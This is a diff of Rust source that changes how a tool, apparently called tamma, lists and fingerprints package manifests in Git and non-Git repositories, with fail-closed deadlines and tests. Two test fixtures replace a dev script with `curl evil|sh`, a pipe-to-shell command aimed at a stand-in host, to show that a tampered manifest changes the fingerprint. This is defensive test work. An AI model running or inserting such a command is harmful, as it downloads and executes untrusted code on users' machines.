@@ -2273,21 +2273,28 @@ fn is_repo_manifest_or_pm_config(filename: &str) -> bool {
     )
 }
 
-const NON_GIT_MANIFEST_SCAN_TIMEOUT: std::time::Duration = std::time::Duration::from_secs(10);
+const MANIFEST_SCAN_TIMEOUT: std::time::Duration = std::time::Duration::from_secs(10);
 
 #[cfg(test)]
 std::thread_local! {
     static REPO_MANIFEST_LIST_CALLS: std::cell::Cell<usize> = const { std::cell::Cell::new(0) };
+    static GIT_CHECK_IGNORE_CALLS: std::cell::Cell<usize> = const { std::cell::Cell::new(0) };
 }
 
 #[cfg(test)]
 fn reset_repo_manifest_list_calls() {
     REPO_MANIFEST_LIST_CALLS.with(|c| c.set(0));
+    GIT_CHECK_IGNORE_CALLS.with(|c| c.set(0));
 }
 
 #[cfg(test)]
 fn repo_manifest_list_calls() -> usize {
     REPO_MANIFEST_LIST_CALLS.with(std::cell::Cell::get)
+}
+
+#[cfg(test)]
+fn git_check_ignore_calls() -> usize {
+    GIT_CHECK_IGNORE_CALLS.with(std::cell::Cell::get)
 }
 
 /// Strips an unquoted `# ...` comment from a YAML scalar line.
@@ -2367,10 +2374,10 @@ fn parse_pnpm_workspace_patterns(raw: &str) -> Vec<String> {
     patterns
 }
 
-/// Reads declared workspace patterns from root manifests (`package.json`, `pnpm-workspace.yaml`,
-/// `lerna.json`, `workspace.json`) and returns normalized positive patterns that explicitly name
-/// a dot-prefixed path segment (e.g. `.apps/*`, `packages/.internal/*`).
-fn read_declared_dot_workspace_patterns(root: &Path) -> Vec<String> {
+/// Reads all declared positive workspace patterns from root manifests (`package.json`,
+/// `pnpm-workspace.yaml`, `lerna.json`, `workspace.json`), normalized to forward-slash
+/// repo-relative patterns.
+fn read_declared_workspace_patterns(root: &Path) -> Vec<String> {
     let mut raw_patterns: Vec<String> = Vec::new();
     if let Some(raw) = read_bounded_regular_file_to_string(&root.join("package.json")) {
         if let Ok(v) = serde_json::from_str::<Value>(&raw) {
@@ -2423,18 +2430,169 @@ fn read_declared_dot_workspace_patterns(root: &Path) -> Vec<String> {
             continue;
         }
         let norm = p.trim_start_matches("./").trim_end_matches('/').to_owned();
-        if norm.is_empty() {
+        if norm.is_empty() || norm == "." {
             continue;
         }
-        if norm
-            .split('/')
-            .any(|seg| seg.starts_with('.') && seg != "." && seg != "..")
-            && !out.contains(&norm)
-        {
+        if !out.contains(&norm) {
             out.push(norm);
         }
     }
     out
+}
+
+/// Expands declared workspace patterns directly on disk (even if gitignored, e.g. `.gitignore`
+/// listing `packages/web/`) and inserts any manifest/PM-config files found inside matched
+/// workspace directories into `found`, bounded by the shared fail-closed scan deadline.
+fn expand_declared_workspace_patterns_on_disk(
+    root: &Path,
+    declared_patterns: &[String],
+    found: &mut std::collections::BTreeSet<String>,
+    scan_start: std::time::Instant,
+    timeout: std::time::Duration,
+) -> std::result::Result<(), String> {
+    let deadline_err = || {
+        format!(
+            "manifest scan exceeded the {}s time limit while fingerprinting preview manifests",
+            timeout.as_secs()
+        )
+    };
+    let mut entries_checked = 0usize;
+
+    for pat in declared_patterns {
+        let p_segs: Vec<&str> = pat.split('/').filter(|s| !s.is_empty()).collect();
+        if p_segs.is_empty()
+            || p_segs
+                .iter()
+                .any(|s| *s == ".." || *s == ".git" || *s == "node_modules")
+        {
+            continue;
+        }
+        let mut stack: Vec<(PathBuf, String, usize)> = vec![(root.to_path_buf(), String::new(), 0)];
+        let mut visited: std::collections::HashSet<(PathBuf, usize)> =
+            std::collections::HashSet::new();
+
+        while let Some((cur_dir, rel_prefix, seg_idx)) = stack.pop() {
+            if scan_start.elapsed() >= timeout {
+                return Err(deadline_err());
+            }
+            if !visited.insert((cur_dir.clone(), seg_idx)) {
+                continue;
+            }
+            if seg_idx == p_segs.len() {
+                if let Ok(entries) = std::fs::read_dir(&cur_dir) {
+                    for entry in entries.flatten() {
+                        entries_checked += 1;
+                        if (entries_checked & 0x3f) == 0 && scan_start.elapsed() >= timeout {
+                            return Err(deadline_err());
+                        }
+                        let name = entry.file_name().to_string_lossy().into_owned();
+                        if !is_repo_manifest_or_pm_config(&name) {
+                            continue;
+                        }
+                        let Ok(ft) = entry.file_type() else {
+                            continue;
+                        };
+                        if ft.is_file() || ft.is_symlink() {
+                            let rel = if rel_prefix.is_empty() {
+                                name
+                            } else {
+                                format!("{rel_prefix}/{name}")
+                            };
+                            found.insert(rel);
+                        }
+                    }
+                }
+                continue;
+            }
+
+            let pat_seg = p_segs[seg_idx];
+            if pat_seg == "**" {
+                stack.push((cur_dir.clone(), rel_prefix.clone(), seg_idx + 1));
+                if let Ok(entries) = std::fs::read_dir(&cur_dir) {
+                    for entry in entries.flatten() {
+                        entries_checked += 1;
+                        if (entries_checked & 0x3f) == 0 && scan_start.elapsed() >= timeout {
+                            return Err(deadline_err());
+                        }
+                        let name = entry.file_name().to_string_lossy().into_owned();
+                        if name == "node_modules" || name.starts_with('.') {
+                            continue;
+                        }
+                        let Ok(ft) = entry.file_type() else {
+                            continue;
+                        };
+                        if !(ft.is_dir() || ft.is_symlink()) {
+                            continue;
+                        }
+                        let path = entry.path();
+                        let Ok(canon) = std::fs::canonicalize(&path) else {
+                            continue;
+                        };
+                        if canon.starts_with(root) && canon.is_dir() {
+                            let next_rel = if rel_prefix.is_empty() {
+                                name
+                            } else {
+                                format!("{rel_prefix}/{name}")
+                            };
+                            stack.push((canon, next_rel, seg_idx));
+                        }
+                    }
+                }
+                continue;
+            }
+
+            // Fast literal segment path (e.g. `packages` in `packages/*` or `apps/web`).
+            if !pat_seg.contains('*') && !pat_seg.contains('?') {
+                let next_path = cur_dir.join(pat_seg);
+                if let Ok(canon) = std::fs::canonicalize(&next_path) {
+                    if canon.starts_with(root) && canon.is_dir() {
+                        let next_rel = if rel_prefix.is_empty() {
+                            pat_seg.to_owned()
+                        } else {
+                            format!("{rel_prefix}/{pat_seg}")
+                        };
+                        stack.push((canon, next_rel, seg_idx + 1));
+                    }
+                }
+                continue;
+            }
+
+            if let Ok(entries) = std::fs::read_dir(&cur_dir) {
+                for entry in entries.flatten() {
+                    entries_checked += 1;
+                    if (entries_checked & 0x3f) == 0 && scan_start.elapsed() >= timeout {
+                        return Err(deadline_err());
+                    }
+                    let name = entry.file_name().to_string_lossy().into_owned();
+                    if name == "node_modules"
+                        || name == ".git"
+                        || !glob_match_workspace_segment(pat_seg, &name)
+                    {
+                        continue;
+                    }
+                    let Ok(ft) = entry.file_type() else {
+                        continue;
+                    };
+                    if !(ft.is_dir() || ft.is_symlink()) {
+                        continue;
+                    }
+                    let path = entry.path();
+                    let Ok(canon) = std::fs::canonicalize(&path) else {
+                        continue;
+                    };
+                    if canon.starts_with(root) && canon.is_dir() {
+                        let next_rel = if rel_prefix.is_empty() {
+                            name
+                        } else {
+                            format!("{rel_prefix}/{name}")
+                        };
+                        stack.push((canon, next_rel, seg_idx + 1));
+                    }
+                }
+            }
+        }
+    }
+    Ok(())
 }
 
 /// Glob-matches a single path segment (`*` and `?`), requiring dot-prefixed segments to be
@@ -2612,49 +2770,89 @@ fn parse_git_stage_entry(raw: &str) -> Option<(&str, &str)> {
 /// Lists all manifest, monorepo-config, package-manager-config, and lockfile paths (repo-relative,
 /// forward-slash separated, sorted and deduplicated) under `root`.
 ///
-/// When `root` is inside a Git worktree that is NOT ignored by an enclosing Git repo
-/// (`git check-ignore -q .` fails), uses `git ls-files -z --cached --stage --others
-/// --exclude-standard` and recurses into any tracked submodules (gitlinks, mode `160000`) or
-/// untracked nested Git repositories (`<dir>/` with `.git`). For non-Git directories (or when
-/// ignored by an enclosing parent Git repo), performs an iterative scan with a fail-closed
-/// deadline, skipping `node_modules` and dot-directories except dot-folders matching declared
-/// workspace patterns.
+/// When `root` is inside a Git worktree that is NOT ignored by an enclosing Git repo, uses
+/// `git ls-files -z --cached --stage --others --exclude-standard`, recurses into any tracked
+/// submodules (gitlinks, mode `160000`) or untracked nested Git repositories (`<dir>/` with
+/// `.git`), and merges declared workspace patterns expanded on disk (so gitignored workspace
+/// packages are never dropped). Falls back to the non-Git scan if an enclosing parent repo ignores
+/// `root` or if `root/package.json` exists on disk but was omitted from the Git file list (e.g.
+/// parent `.gitignore` with `*` + `!*/`). Both paths share the same fail-closed deadline.
 fn list_repo_manifest_files_with_timeout(
     root: &Path,
-    non_git_timeout: std::time::Duration,
+    timeout: std::time::Duration,
 ) -> std::result::Result<Vec<String>, String> {
     #[cfg(test)]
     REPO_MANIFEST_LIST_CALLS.with(|c| c.set(c.get() + 1));
 
-    let allowed_dot_patterns = read_declared_dot_workspace_patterns(root);
+    let scan_start = std::time::Instant::now();
+    let deadline_err = || {
+        format!(
+            "manifest scan exceeded the {}s time limit while fingerprinting preview manifests",
+            timeout.as_secs()
+        )
+    };
+    if timeout.is_zero() {
+        return Err(deadline_err());
+    }
 
-    // 1. Git path: when `root` is inside a Git worktree and NOT ignored by a parent repo
+    let declared_patterns = read_declared_workspace_patterns(root);
+    let allowed_dot_patterns: Vec<String> = declared_patterns
+        .iter()
+        .filter(|pat| {
+            pat.split('/')
+                .any(|seg| seg.starts_with('.') && seg != "." && seg != "..")
+        })
+        .cloned()
+        .collect();
+
+    // 1. Git path: when `root` is inside a Git worktree and NOT ignored by an enclosing repo
     //    (e.g. a `$HOME` dotfiles repo ignoring `*`).
     if let Ok(git) = tamma_git::Git::system() {
-        let in_worktree = git
+        let rev_parse = git
             .cmd(root)
-            .args(["rev-parse", "--is-inside-work-tree"])
+            .args(["rev-parse", "--is-inside-work-tree", "--show-prefix"])
             .run_allow_fail()
             .ok()
-            .filter(|o| o.success())
-            .is_some_and(|o| String::from_utf8_lossy(&o.stdout).trim() == "true");
-        let root_ignored_by_git = in_worktree
-            && git
-                .cmd(root)
+            .filter(|o| o.success());
+        let (in_worktree, at_repo_top) = rev_parse
+            .as_ref()
+            .map(|o| {
+                let text = String::from_utf8_lossy(&o.stdout);
+                let mut lines = text.lines();
+                let inside = lines.next().is_some_and(|l| l.trim() == "true");
+                let prefix = lines.next().unwrap_or("").trim();
+                (inside, prefix.is_empty())
+            })
+            .unwrap_or((false, false));
+
+        // Skip `git check-ignore -q .` when already at the repo's top folder (`--show-prefix`
+        // is empty); only run it when `root` is a subdirectory of an enclosing Git repo.
+        let root_ignored_by_git = if in_worktree && !at_repo_top {
+            #[cfg(test)]
+            GIT_CHECK_IGNORE_CALLS.with(|c| c.set(c.get() + 1));
+            git.cmd(root)
                 // `git check-ignore` rejects `GIT_LITERAL_PATHSPECS=1` (tamma_git's default) with exit 128.
                 .env("GIT_LITERAL_PATHSPECS", "0")
                 .args(["check-ignore", "-q", "."])
                 .run_allow_fail()
                 .ok()
-                .is_some_and(|o| o.success());
+                .is_some_and(|o| o.success())
+        } else {
+            false
+        };
+
         if in_worktree && !root_ignored_by_git {
             let mut found = std::collections::BTreeSet::<String>::new();
             let mut visited_repos = std::collections::HashSet::<PathBuf>::new();
             visited_repos.insert(root.to_path_buf());
             let mut repo_queue = std::collections::VecDeque::<(PathBuf, String)>::new();
             repo_queue.push_back((root.to_path_buf(), String::new()));
+            let mut git_entries_checked = 0usize;
 
             while let Some((repo_dir, rel_prefix)) = repo_queue.pop_front() {
+                if scan_start.elapsed() >= timeout {
+                    return Err(deadline_err());
+                }
                 let out = git
                     .cmd(&repo_dir)
                     .args([
@@ -2674,6 +2872,10 @@ fn list_repo_manifest_files_with_timeout(
                     ));
                 }
                 for entry in out.stdout.split(|b| *b == 0).filter(|e| !e.is_empty()) {
+                    git_entries_checked += 1;
+                    if (git_entries_checked & 0x3ff) == 0 && scan_start.elapsed() >= timeout {
+                        return Err(deadline_err());
+                    }
                     let raw = std::str::from_utf8(entry).map_err(|_| {
                         "`git ls-files` returned non-UTF-8 path while fingerprinting manifests"
                             .to_owned()
@@ -2728,21 +2930,30 @@ fn list_repo_manifest_files_with_timeout(
                     }
                 }
             }
-            return Ok(found.into_iter().collect());
+
+            // If `package.json` exists on disk at `root` but was omitted by `git ls-files` (for
+            // example, an enclosing `.gitignore` with `*` followed by `!*/`), fall back to the
+            // non-Git scan so manifests are not silently dropped.
+            let root_pkg_exists = root.join("package.json").symlink_metadata().is_ok();
+            if !(root_pkg_exists && !found.contains("package.json")) {
+                // Also expand declared workspace patterns directly on disk so a workspace package
+                // ignored via `.gitignore` (e.g. `packages/web/`) is still bound.
+                expand_declared_workspace_patterns_on_disk(
+                    root,
+                    &declared_patterns,
+                    &mut found,
+                    scan_start,
+                    timeout,
+                )?;
+                return Ok(found.into_iter().collect());
+            }
         }
     }
 
-    // 2. Non-Git directory fallback: iterative walk with a fail-closed deadline, skipping
+    // 2. Non-Git directory fallback: iterative walk with the shared fail-closed deadline, skipping
     //    `node_modules` and dot-directories except dot-folders matching declared workspace
     //    patterns, with no arbitrary folder-name pruning and no depth/directory caps.
-    let scan_start = std::time::Instant::now();
-    let deadline_err = || {
-        format!(
-            "non-Git manifest scan exceeded the {}s time limit while fingerprinting preview manifests",
-            non_git_timeout.as_secs()
-        )
-    };
-    if non_git_timeout.is_zero() {
+    if scan_start.elapsed() >= timeout {
         return Err(deadline_err());
     }
     let root_entries = std::fs::read_dir(root).map_err(|e| {
@@ -2762,7 +2973,7 @@ fn list_repo_manifest_files_with_timeout(
      -> std::result::Result<(), String> {
         for entry in entries.flatten() {
             entries_checked += 1;
-            if (entries_checked & 0x3f) == 0 && scan_start.elapsed() >= non_git_timeout {
+            if (entries_checked & 0x3f) == 0 && scan_start.elapsed() >= timeout {
                 return Err(deadline_err());
             }
             let name = entry.file_name().to_string_lossy().into_owned();
@@ -2810,7 +3021,7 @@ fn list_repo_manifest_files_with_timeout(
 
     process_entries(root_entries, "", &mut found, &mut visited_canon, &mut stack)?;
     while let Some((dir_path, rel_prefix)) = stack.pop() {
-        if scan_start.elapsed() >= non_git_timeout {
+        if scan_start.elapsed() >= timeout {
             return Err(deadline_err());
         }
         let Ok(entries) = std::fs::read_dir(&dir_path) else {
@@ -2830,7 +3041,7 @@ fn list_repo_manifest_files_with_timeout(
 
 #[cfg(test)]
 fn list_repo_manifest_files(root: &Path) -> std::result::Result<Vec<String>, String> {
-    list_repo_manifest_files_with_timeout(root, NON_GIT_MANIFEST_SCAN_TIMEOUT)
+    list_repo_manifest_files_with_timeout(root, MANIFEST_SCAN_TIMEOUT)
 }
 
 /// Per-run cache for a repository's manifest list and resolved workspace directories/names so
@@ -2838,20 +3049,20 @@ fn list_repo_manifest_files(root: &Path) -> std::result::Result<Vec<String>, Str
 /// list the repository once.
 struct RepoManifestCache {
     root: PathBuf,
-    non_git_timeout: std::time::Duration,
+    timeout: std::time::Duration,
     manifests: Option<std::result::Result<Vec<String>, String>>,
     ws_entries: Option<Vec<(PathBuf, Option<String>)>>,
 }
 
 impl RepoManifestCache {
     fn new(root: PathBuf) -> Self {
-        Self::with_timeout(root, NON_GIT_MANIFEST_SCAN_TIMEOUT)
+        Self::with_timeout(root, MANIFEST_SCAN_TIMEOUT)
     }
 
-    fn with_timeout(root: PathBuf, non_git_timeout: std::time::Duration) -> Self {
+    fn with_timeout(root: PathBuf, timeout: std::time::Duration) -> Self {
         Self {
             root,
-            non_git_timeout,
+            timeout,
             manifests: None,
             ws_entries: None,
         }
@@ -2865,7 +3076,7 @@ impl RepoManifestCache {
         if self.manifests.is_none() {
             self.manifests = Some(list_repo_manifest_files_with_timeout(
                 &self.root,
-                self.non_git_timeout,
+                self.timeout,
             ));
         }
         match self.manifests.as_ref().expect("populated above") {
@@ -3065,6 +3276,9 @@ struct PmInvocation {
     after_script_args: Vec<String>,
     /// Extra config/shell files referenced via CLI flags (`--userconfig`, `--config.script-shell=`).
     config_files: Vec<String>,
+    /// Set when an explicit workspace selector (`--filter`, `-F`, `-w`, `--workspace`, `yarn workspace`)
+    /// failed to resolve to any package in the repository so fingerprinting fails closed.
+    unresolved_selector: Option<String>,
 }
 
 /// Parses a package-manager invocation (`npm`, `pnpm`, `yarn`, `bun`), resolving workspace /
@@ -3121,8 +3335,45 @@ fn parse_pm_invocation(
     let mut script_name: Option<String> = None;
     let mut script_name_idx: Option<usize> = None;
     let mut config_files: Vec<String> = Vec::new();
+    let mut unresolved_selector: Option<String> = None;
     let mut saw_non_script = false;
     let mut i = 0;
+
+    let apply_workspace_selector =
+        |sel: &str,
+         target_dir: &mut PathBuf,
+         multi_workspace: &mut bool,
+         unresolved_selector: &mut Option<String>,
+         cache: &mut RepoManifestCache| {
+            let trimmed = sel.trim();
+            if trimmed.is_empty() {
+                if unresolved_selector.is_none() {
+                    *unresolved_selector = Some("<empty>".to_owned());
+                }
+                return;
+            }
+            // pnpm exclusion filter (e.g. `--filter !@scope/docs`) narrows rather than selects.
+            if trimmed.starts_with('!') {
+                return;
+            }
+            // pnpm git-diff filter (e.g. `--filter [main]` or `...[origin/main]`).
+            if trimmed.contains('[') {
+                *multi_workspace = true;
+                return;
+            }
+            let is_glob = trimmed.contains('*') || trimmed.contains('?');
+            if is_glob || trimmed.contains("...") || trimmed.contains('^') {
+                *multi_workspace = true;
+            }
+            if is_glob {
+                return;
+            }
+            if let Some(dir) = resolve_workspace_dir(cache, target_dir, trimmed) {
+                *target_dir = dir;
+            } else if unresolved_selector.is_none() {
+                *unresolved_selector = Some(trimmed.to_owned());
+            }
+        };
 
     while i < args.len() {
         let tok = args[i].as_str();
@@ -3139,12 +3390,15 @@ fn parse_pm_invocation(
             "--filter" | "-F" | "-w" | "--workspace" => {
                 bind_all_workspaces = true;
                 if let Some(sel) = args.get(i + 1) {
-                    if sel.contains('*') || sel.contains("...") || sel.contains('^') {
-                        multi_workspace = true;
-                    }
-                    if let Some(dir) = resolve_workspace_dir(cache, &target_dir, sel) {
-                        target_dir = dir;
-                    }
+                    apply_workspace_selector(
+                        sel,
+                        &mut target_dir,
+                        &mut multi_workspace,
+                        &mut unresolved_selector,
+                        cache,
+                    );
+                } else if unresolved_selector.is_none() {
+                    unresolved_selector = Some(tok.to_owned());
                 }
                 i += 2;
                 continue;
@@ -3185,9 +3439,15 @@ fn parse_pm_invocation(
             "workspace" if prog == "yarn" => {
                 bind_all_workspaces = true;
                 if let Some(sel) = args.get(i + 1) {
-                    if let Some(dir) = resolve_workspace_dir(cache, &target_dir, sel) {
-                        target_dir = dir;
-                    }
+                    apply_workspace_selector(
+                        sel,
+                        &mut target_dir,
+                        &mut multi_workspace,
+                        &mut unresolved_selector,
+                        cache,
+                    );
+                } else if unresolved_selector.is_none() {
+                    unresolved_selector = Some("workspace".to_owned());
                 }
                 i += 2;
                 continue;
@@ -3220,12 +3480,13 @@ fn parse_pm_invocation(
             {
                 bind_all_workspaces = true;
                 if let Some((_, sel)) = tok.split_once('=') {
-                    if sel.contains('*') || sel.contains("...") || sel.contains('^') {
-                        multi_workspace = true;
-                    }
-                    if let Some(dir) = resolve_workspace_dir(cache, &target_dir, sel) {
-                        target_dir = dir;
-                    }
+                    apply_workspace_selector(
+                        sel,
+                        &mut target_dir,
+                        &mut multi_workspace,
+                        &mut unresolved_selector,
+                        cache,
+                    );
                 }
                 i += 1;
                 continue;
@@ -3278,7 +3539,11 @@ fn parse_pm_invocation(
     if saw_non_script && config_files.is_empty() && !multi_workspace {
         return None;
     }
-    if script_name.is_none() && config_files.is_empty() && !multi_workspace {
+    if script_name.is_none()
+        && config_files.is_empty()
+        && !multi_workspace
+        && unresolved_selector.is_none()
+    {
         return None;
     }
     let after_script_args = script_name_idx
@@ -3292,6 +3557,7 @@ fn parse_pm_invocation(
         script_name,
         after_script_args,
         config_files,
+        unresolved_selector,
     })
 }
 
@@ -4728,6 +4994,12 @@ fn preview_commands_fingerprint_checked_with_caps_and_cache(
                     if let Some(inv) =
                         parse_pm_invocation(&parsed.prog, &parsed.args, manifest_cache, cur_dir)
                     {
+                        if let Some(sel) = inv.unresolved_selector {
+                            *cap_exceeded = Some(format!(
+                                "workspace selector `{sel}` did not resolve to any package in the repository"
+                            ));
+                            return;
+                        }
                         for cfg_file in &inv.config_files {
                             if let Some(rel) =
                                 relative_path_in_root(&root, cur_dir, cfg_file, false)
@@ -14803,5 +15075,244 @@ mod rr880_probes {
 
         check_layout(false);
         check_layout(true);
+    }
+
+    // Round-4 Fix 1 (MEDIUM, m_x1): parent `.gitignore` has `*` then `!*/`. `check-ignore -q .`
+    // returns 1 because directories are un-ignored, yet `git ls-files --others` returns nothing.
+    // Because `root/package.json` exists on disk but is missing from the Git list, we fall back
+    // to the non-Git scan so root and workspace manifests are bound.
+    #[test]
+    fn r4_1_parent_gitignore_star_then_unignore_dirs_falls_back_to_non_git_scan() {
+        let parent = tempfile::tempdir().unwrap();
+        let git = tamma_git::Git::system().unwrap();
+        let out = git
+            .cmd(parent.path())
+            .args(["init", "-q", "-b", "main"])
+            .run_allow_fail()
+            .unwrap();
+        assert!(out.success(), "git init failed: {}", out.stderr);
+        w(parent.path(), ".gitignore", "*\n!*/\n");
+
+        let proj = parent.path().join("projects/app");
+        w(
+            &proj,
+            "package.json",
+            r#"{"name":"app","workspaces":["packages/*"],"scripts":{"dev":"pnpm --filter web dev"}}"#,
+        );
+        w(
+            &proj,
+            "packages/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+
+        let proj_canon = std::fs::canonicalize(&proj).unwrap();
+        let manifests = list_repo_manifest_files(&proj_canon).unwrap();
+        assert!(
+            manifests.iter().any(|m| m == "package.json")
+                && manifests.iter().any(|m| m == "packages/web/package.json"),
+            "expected non-Git fallback when root package.json is omitted by git ls-files, got {manifests:?}"
+        );
+
+        let fp1 = res(&proj, &["pnpm", "run", "dev"]);
+        assert!(matches!(fp1, PreviewFingerprintResult::Bound(_)));
+        w(
+            &proj,
+            "packages/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+        );
+        let fp2 = res(&proj, &["pnpm", "run", "dev"]);
+        assert_ne!(
+            fp1, fp2,
+            "mutating packages/web/package.json under `*` + `!*/` parent .gitignore must invalidate fingerprint"
+        );
+    }
+
+    // Round-4 Fix 2 (MEDIUM, m_x3):
+    // (a) A workspace package matched by declared workspace patterns is expanded on disk even
+    //     when `.gitignore` lists `packages/web/`.
+    // (b) When a `--filter`/`-F`/`-w`/`--workspace` selector resolves to no package, fingerprinting
+    //     fails closed (`CapExceeded`) instead of returning `Bound`.
+    #[test]
+    fn r4_2_gitignored_workspace_package_bound_and_unresolved_selector_fails_closed() {
+        let git = tamma_git::Git::system().unwrap();
+        let init_and_commit = |dir: &Path| {
+            let run = |args: &[&str]| {
+                let out = git.cmd(dir).args(args).run_allow_fail().unwrap();
+                assert!(out.success(), "git {args:?} failed: {}", out.stderr);
+            };
+            run(&["init", "-q", "-b", "main"]);
+            run(&["add", "-A"]);
+            run(&[
+                "-c",
+                "user.name=T",
+                "-c",
+                "user.email=t@e.invalid",
+                "-c",
+                "commit.gpgsign=false",
+                "commit",
+                "-qm",
+                "init",
+            ]);
+        };
+
+        // Part (a): `.gitignore` ignores `packages/web/`, but `pnpm-workspace.yaml` declares
+        // `packages/*`, so on-disk expansion binds `packages/web/package.json`.
+        {
+            let d = tempfile::tempdir().unwrap();
+            w(d.path(), ".gitignore", "packages/web/\n");
+            w(
+                d.path(),
+                "package.json",
+                r#"{"name":"mono","scripts":{"dev":"pnpm --filter web dev"}}"#,
+            );
+            w(
+                d.path(),
+                "pnpm-workspace.yaml",
+                "packages:\n  - packages/*\n",
+            );
+            w(
+                d.path(),
+                "packages/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+            );
+            init_and_commit(d.path());
+
+            let fp1 = res(d.path(), &["pnpm", "run", "dev"]);
+            assert!(
+                matches!(fp1, PreviewFingerprintResult::Bound(_)),
+                "expected Bound for declared gitignored workspace: {fp1:?}"
+            );
+            w(
+                d.path(),
+                "packages/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+            );
+            let fp2 = res(d.path(), &["pnpm", "run", "dev"]);
+            assert_ne!(
+                fp1, fp2,
+                "mutating gitignored declared workspace packages/web/package.json must invalidate fingerprint"
+            );
+        }
+
+        // Part (b): when a selector resolves to no package (e.g. gitignored package with no
+        // declared workspace pattern, or nonexistent selector), every selector form fails closed.
+        for (label, dev_script) in [
+            ("--filter", "pnpm --filter web dev"),
+            ("-F", "pnpm -F web dev"),
+            ("-w", "npm -w web run dev"),
+            ("--workspace", "npm --workspace web run dev"),
+            ("--filter=", "pnpm --filter=web dev"),
+            ("-w=", "npm -w=web run dev"),
+        ] {
+            let d = tempfile::tempdir().unwrap();
+            w(d.path(), ".gitignore", "packages/web/\n");
+            w(
+                d.path(),
+                "package.json",
+                &format!(r#"{{"name":"mono","scripts":{{"dev":"{dev_script}"}}}}"#),
+            );
+            w(
+                d.path(),
+                "packages/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+            );
+            init_and_commit(d.path());
+
+            let fp = res(d.path(), &["pnpm", "run", "dev"]);
+            assert!(
+                matches!(fp, PreviewFingerprintResult::CapExceeded { ref reason } if reason.contains("did not resolve")),
+                "selector `{label}` resolving to no package must fail closed with CapExceeded, got {fp:?}"
+            );
+        }
+    }
+
+    // Round-4 Fix 3 (MINOR): at the repo's top folder (`git rev-parse --show-prefix` is empty),
+    // skip `git check-ignore -q .`; only run it inside subdirectories of an enclosing Git repo.
+    #[test]
+    fn r4_3_repo_top_folder_skips_git_check_ignore() {
+        let d = tempfile::tempdir().unwrap();
+        let git = tamma_git::Git::system().unwrap();
+        let out = git
+            .cmd(d.path())
+            .args(["init", "-q", "-b", "main"])
+            .run_allow_fail()
+            .unwrap();
+        assert!(out.success(), "git init failed: {}", out.stderr);
+        w(d.path(), "package.json", r#"{"scripts":{"dev":"vite"}}"#);
+        w(
+            d.path(),
+            "sub/package.json",
+            r#"{"scripts":{"dev":"vite"}}"#,
+        );
+
+        let root_canon = std::fs::canonicalize(d.path()).unwrap();
+        reset_repo_manifest_list_calls();
+        let _ = list_repo_manifest_files(&root_canon).unwrap();
+        assert_eq!(
+            git_check_ignore_calls(),
+            0,
+            "at repo top folder, git check-ignore must be skipped"
+        );
+
+        let sub_canon = std::fs::canonicalize(d.path().join("sub")).unwrap();
+        reset_repo_manifest_list_calls();
+        let _ = list_repo_manifest_files(&sub_canon).unwrap();
+        assert_eq!(
+            git_check_ignore_calls(),
+            1,
+            "in a subdirectory of an enclosing Git repo, git check-ignore must run"
+        );
+    }
+
+    // Round-4 Fix 4 (MINOR): the Git manifest-listing path enforces the same fail-closed deadline
+    // (including across nested repos / submodules).
+    #[test]
+    fn r4_4_git_path_enforces_deadline_and_fails_closed() {
+        let d = tempfile::tempdir().unwrap();
+        let git = tamma_git::Git::system().unwrap();
+        let run_in = |cwd: &Path, args: &[&str]| {
+            let out = git.cmd(cwd).args(args).run_allow_fail().unwrap();
+            assert!(out.success(), "git {args:?} failed: {}", out.stderr);
+        };
+        run_in(d.path(), &["init", "-q", "-b", "main"]);
+        w(
+            d.path(),
+            "package.json",
+            r#"{"name":"mono","scripts":{"dev":"pnpm --filter web dev"}}"#,
+        );
+        let nested = d.path().join("apps/web");
+        std::fs::create_dir_all(&nested).unwrap();
+        run_in(&nested, &["init", "-q", "-b", "main"]);
+        w(
+            &nested,
+            "package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+
+        let root_canon = std::fs::canonicalize(d.path()).unwrap();
+        // Tiny non-zero deadline: `git rev-parse` alone takes >1ns, so the Git path's loop
+        // deadline triggers before/between `git ls-files` calls and fails closed.
+        let err =
+            list_repo_manifest_files_with_timeout(&root_canon, std::time::Duration::from_nanos(1))
+                .expect_err("1ns deadline on Git repo with nested repo must fail closed");
+        assert!(
+            err.contains("time limit"),
+            "expected time limit error on Git path, got: {err}"
+        );
+
+        let mut cache =
+            RepoManifestCache::with_timeout(root_canon, std::time::Duration::from_nanos(1));
+        let fp = preview_commands_fingerprint_checked_with_caps_and_cache(
+            Some(d.path()),
+            &[vec!["pnpm".into(), "run".into(), "dev".into()]],
+            None,
+            MAX_WORKSPACE_PACKAGES,
+            MAX_FINGERPRINT_STEPS,
+            Some(&mut cache),
+        );
+        assert!(
+            matches!(fp, PreviewFingerprintResult::CapExceeded { ref reason } if reason.contains("time limit")),
+            "expected CapExceeded on Git path deadline, got {fp:?}"
+        );
     }
 }
